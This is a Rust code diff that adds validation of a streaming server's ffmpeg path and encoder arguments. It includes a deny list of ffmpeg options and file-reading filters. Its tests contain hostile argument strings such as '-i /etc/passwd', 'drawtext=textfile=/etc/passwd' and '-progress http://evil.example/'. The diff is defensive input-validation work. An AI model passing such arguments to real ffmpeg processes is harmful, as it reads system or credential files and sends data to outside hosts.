@@ -188,6 +188,9 @@ impl Settings {
         {
             return Err("public URL must start with http:// or https://".into());
         }
+        self.ffmpeg_path = self.ffmpeg_path.trim().to_string();
+        check_ffmpeg_path(&self.ffmpeg_path)?;
+        check_ffmpeg_args(&self.ffmpeg_h264_args)?;
         for s in &self.xmltv_sources {
             if !(s.url.starts_with("http://") || s.url.starts_with("https://")) {
                 return Err(format!("invalid XMLTV URL: {}", s.url));
@@ -195,6 +198,73 @@ impl Settings {
         }
         Ok(())
     }
+}
+
+/// The panel may choose which ffmpeg runs, not which program: `ffmpeg`, `ffmpeg7` or an
+/// absolute path to one (e.g. /usr/lib/jellyfin-ffmpeg/ffmpeg).
+fn check_ffmpeg_path(p: &str) -> Result<(), String> {
+    let path = std::path::Path::new(p);
+    let name = path.file_name().and_then(|n| n.to_str()).unwrap_or("");
+    let plain = path
+        .components()
+        .all(|c| !matches!(c, std::path::Component::ParentDir));
+    if name.starts_with("ffmpeg") && plain && (p == name || path.is_absolute()) {
+        Ok(())
+    } else {
+        Err("ffmpeg path: the program must be called ffmpeg (a name or a full path)".into())
+    }
+}
+
+/// Encoder options only: nothing that opens further files or addresses. Hardware devices
+/// under /dev/dri are allowed.
+fn check_ffmpeg_args(args: &str) -> Result<(), String> {
+    const FLAGS: [&str; 6] = ["-an", "-sn", "-dn", "-vn", "-shortest", "-copyts"];
+    const DENIED: [&str; 12] = [
+        "-i",
+        "-y",
+        "-n",
+        "-f",
+        "-report",
+        "-progress",
+        "-attach",
+        "-passlogfile",
+        "-vstats",
+        "-vstats_file",
+        "-sdp_file",
+        "-stats_enc_post",
+    ];
+    // filters and sources that read or write files
+    const FILES: [&str; 6] = ["movie=", "file=", "filename=", "file:", "://", "subtitles="];
+    let bad = |a: &str| Err(format!("ffmpeg arguments: {a} is not allowed"));
+    let mut value_expected = false;
+    for a in crate::pipeline::shell_split(args) {
+        let option = a.len() > 1
+            && a.starts_with('-')
+            && !a[1..].starts_with(|c: char| c.is_ascii_digit() || c == '.');
+        if option {
+            if a.starts_with("-/")
+                || a.starts_with("-filter_script")
+                || a.starts_with("-dump_attachment")
+                || a.starts_with("-stats_")
+                || DENIED.contains(&a.as_str())
+            {
+                return bad(&a);
+            }
+            value_expected = !FLAGS.contains(&a.as_str());
+            continue;
+        }
+        let device = a.replace("/dev/dri/", "");
+        if !value_expected
+            || device.starts_with(['/', '.', '~'])
+            || device.contains(":/")
+            || device.contains("=/")
+            || FILES.iter().any(|f| device.contains(f))
+        {
+            return bad(&a);
+        }
+        value_expected = false;
+    }
+    Ok(())
 }
 
 /// Anything an address can be checked against (networks or ACL entries incl. host names).
@@ -245,5 +315,44 @@ mod tests {
         // missing JSON fields are filled with defaults
         let p: Settings = serde_json::from_str(r#"{"server_name":"x"}"#).unwrap();
         assert_eq!(p.hls_window, 8);
+    }
+
+    #[test]
+    fn ffmpeg_settings_cannot_run_or_open_something_else() {
+        for p in [
+            "ffmpeg",
+            "ffmpeg7",
+            "/usr/bin/ffmpeg",
+            "/usr/lib/jellyfin-ffmpeg/ffmpeg",
+        ] {
+            assert!(check_ffmpeg_path(p).is_ok(), "{p}");
+        }
+        for p in ["", "sh", "/bin/sh", "./ffmpeg", "x/ffmpeg", "/a/../ffmpeg"] {
+            assert!(check_ffmpeg_path(p).is_err(), "{p}");
+        }
+        for a in [
+            Settings::default().ffmpeg_h264_args.as_str(),
+            "",
+            "-vaapi_device /dev/dri/renderD128 -vf format=nv12,hwupload -c:v h264_vaapi -qp 23",
+            "-init_hw_device vaapi=va:/dev/dri/renderD128 -c:v h264_vaapi -an",
+            "-vf fps=30000/1001,scale=iw/2:-2 -c:v libx264 -bf -1",
+        ] {
+            assert!(check_ffmpeg_args(a).is_ok(), "{a}");
+        }
+        for a in [
+            "-i /etc/passwd",
+            "-c:v copy out.ts",
+            "-an out.ts",
+            "-c:v copy -y",
+            "-map /var/lib/simply-dvb/simply-dvb.db",
+            "-vf movie=/etc/passwd",
+            "-vf drawtext=textfile=/etc/passwd",
+            "-vf subtitles=x.srt",
+            "-progress http://evil.example/",
+            "-metadata url=http://evil.example/",
+            "-filter_script:v x",
+        ] {
+            assert!(check_ffmpeg_args(a).is_err(), "{a}");
+        }
     }
 }
